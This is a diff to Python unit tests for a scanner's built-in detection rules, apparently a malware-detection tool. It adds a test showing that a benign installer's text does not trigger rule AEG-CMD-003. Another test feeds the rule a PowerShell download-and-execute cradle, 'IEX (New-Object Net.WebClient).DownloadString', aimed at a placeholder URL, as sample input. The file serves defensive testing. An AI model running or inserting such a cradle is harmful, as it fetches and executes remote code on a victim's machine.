@@ -230,12 +230,28 @@ class BuiltinRuleRegressionTests(unittest.TestCase):
 
     def test_powershell_script_download_is_detected(self) -> None:
         context = RuleContext(
-            strings="IEX (New-Object Net.WebClient).DownloadString('http://x')",
+            strings=(
+                "powershell -NoP -c \"IEX (New-Object Net.WebClient)"
+                ".DownloadString('http://x')\""
+            ),
             filename="payload.ps1",
             path=r"C:\Users\Public\payload.ps1",
         )
         matches = {match.rule_id for match in self.store.evaluate(context)}
         self.assertIn("AEG-CMD-003", matches)
+
+    def test_unrelated_powershell_and_download_strings_do_not_match(self) -> None:
+        context = RuleContext(
+            strings=(
+                "PowerShell is a task automation framework.\n"
+                "The Windows API exposes DownloadFile for updates.\n"
+                "Press Next to continue."
+            ),
+            filename="OfficeSetup.exe",
+            path=r"C:\Users\veyr0\Downloads\OfficeSetup.exe",
+        )
+        matches = {match.rule_id for match in self.store.evaluate(context)}
+        self.assertNotIn("AEG-CMD-003", matches)
 
 
 if __name__ == "__main__":
